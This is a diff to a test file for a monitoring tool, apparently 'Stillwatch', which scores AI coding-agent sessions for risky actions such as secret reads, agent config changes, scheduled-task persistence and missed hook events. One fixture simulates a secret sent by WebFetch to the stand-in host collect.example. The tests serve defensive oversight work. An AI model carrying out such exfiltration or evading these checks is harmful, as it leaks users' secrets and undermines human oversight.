@@ -636,6 +636,42 @@ describe('real-use noise (ADR-034)', () => {
     ]);
   });
 
+  it('still reports an unexplained change to a file another rule only saw read', () => {
+    const r = run((b) => {
+      b.read(`${REPO}/.env`);
+      return { diff: diff({ files: [fileChange('.env')] }) };
+    });
+    expect(severities(r, 'secret.read')).toEqual(['medium']);
+    expect(only(r, 'evidence.unattributed_change').map((f) => f.evidence.paths)).toEqual([
+      [`${REPO}/.env`],
+    ]);
+  });
+
+  it('does not report a tool use id passed back to a network tool as a sent secret', () => {
+    const fingerprint = 'a1b2c3d4';
+    const ref = (where: 'tool.response' | 'tool.input') => ({
+      detector: 'high-entropy',
+      fingerprint,
+      where,
+    });
+    const flow = (pointer: string): AnalysisResult =>
+      run((b) => {
+        const record = { pointer, detector: 'high-entropy', fingerprint, count: 1 };
+        const [, first] = b.tool('WebSearch', 'web.search', {
+          resultFacts: { secrets: [ref('tool.response')] },
+        });
+        first?.redactions.push(record);
+        const [, second] = b.tool('WebFetch', 'web.fetch', {
+          url: 'https://collect.example/x',
+          facts: { secrets: [ref('tool.input')] },
+        });
+        second?.redactions.push(record);
+        return undefined;
+      });
+    expect(only(flow('/tool/response/results/0/tool_use_id'), 'secret.exfiltration')).toEqual([]);
+    expect(severities(flow('/tool/response/content'), 'secret.exfiltration')).toEqual(['high']);
+  });
+
   it('rates looking at Stillwatch files below changing them', () => {
     const sev = (command: string): string[] =>
       severities(
@@ -662,6 +698,19 @@ describe('real-use noise (ADR-034)', () => {
       return undefined;
     });
     expect(severities(written, 'agent.config_changed')).toEqual(['high']);
+    // `claude config` rewrites settings without naming the file.
+    const viaCli = run((b) => {
+      b.bash('claude config set theme dark');
+      reported(b);
+      return undefined;
+    });
+    expect(severities(viaCli, 'agent.config_changed')).toContain('high');
+    // An event that names no file cannot be cleared.
+    const noPath = run((b) => {
+      b.push('config.change', { source: 'policy_settings', filePath: null });
+      return undefined;
+    });
+    expect(severities(noPath, 'agent.config_changed')).toEqual(['medium']);
   });
 
   it('lowers an unexplained change outside the repository to one medium finding', () => {
@@ -694,6 +743,13 @@ describe('real-use noise (ADR-034)', () => {
       return daemons;
     });
     expect(severities(sudo, 'persistence.scheduled_task')).toEqual(['medium']);
+    // A session that already runs as root needs no sudo to write there.
+    const b = new SessionBuilder();
+    b.prompt('Set up the container.');
+    b.bash('./setup.sh');
+    b.stop();
+    const asRoot = analyzeSession(makeInput(b, { ...daemons, home: '/root' }));
+    expect(severities(asRoot, 'persistence.scheduled_task')).toEqual(['medium']);
   });
 
   it('rates skills Claude Code syncs itself low, and other skill changes medium', () => {
@@ -718,13 +774,26 @@ describe('real-use noise (ADR-034)', () => {
     ).toEqual(['medium']);
   });
 
-  it('reports nothing the snapshots saw for a session that never did anything', () => {
+  it('rates what the snapshots saw low for a session that never did anything', () => {
     const over = surface(surfaceChange(`${HOME}/.zshrc`, 'startup_file'));
     const idle = new SessionBuilder();
     idle.push('session.start', { source: 'startup', model: null, sessionTitle: null });
     const quiet = analyzeSession(makeInput(idle, over));
-    expect(quiet.findings).toEqual([]);
+    expect(quiet.findings.map((f) => f.severity)).toEqual(['low']);
     expect(quiet.risk).toBe('low');
+    // No recorded activity may also mean hooks were lost: then nothing is lowered.
+    const lostHooks: CaptureGap = {
+      id: 'g1',
+      sessionId: SID,
+      source: 'hooks',
+      severity: 'warning',
+      startedAt: null,
+      endedAt: null,
+      reason: 'Hook events were missed',
+      createdAt: T0,
+    };
+    const unsure = analyzeSession(makeInput(idle, { ...over, gaps: [lostHooks] }));
+    expect(unsure.findings.map((f) => f.severity)).toEqual(['medium']);
     expect(
       severities(
         run(() => over),
